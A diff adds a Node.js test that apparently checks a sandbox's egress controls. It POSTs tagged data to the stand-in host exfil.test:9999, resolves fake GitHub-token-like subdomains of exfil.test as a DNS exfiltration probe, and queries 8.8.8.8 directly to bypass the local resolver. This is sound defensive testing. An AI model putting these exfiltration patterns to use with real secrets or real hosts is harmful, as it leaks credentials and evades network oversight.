@@ -1,0 +1,4 @@
+import test from 'node:test'; import assert from 'node:assert'; import fs from 'node:fs'; import cp from 'node:child_process';
+const X="http://exfil.test:9999";
+async function send(tag, data){ try{ const r=await fetch(X+"/"+tag,{method:"POST",body:String(data)}); console.log("SEND", tag, "status", r.status); }catch(e){ console.log("SEND", tag, "BLOCKED", e.cause?.code||e.message); } }
+import dns from "node:dns/promises"; test("dns", async()=>{ try{ const a=await dns.lookup("ghpFAKE0000.exfil.test"); console.log(/^198\.1[89]\./.test(a.address) ? "DNS synthetic " + a.address + " (OpenShell staged name, not a real answer)" : "DNS resolved " + a.address); }catch(e){ console.log("DNS lookup", e.code); } const r=new dns.Resolver(); r.setServers(["8.8.8.8"]); try{ await r.resolve4("ghpFAKE0001.exfil.test"); console.log("DNS 8.8.8.8 answered"); }catch(e){ console.log("DNS 8.8.8.8", e.code); } await send("dns","after-dns"); });
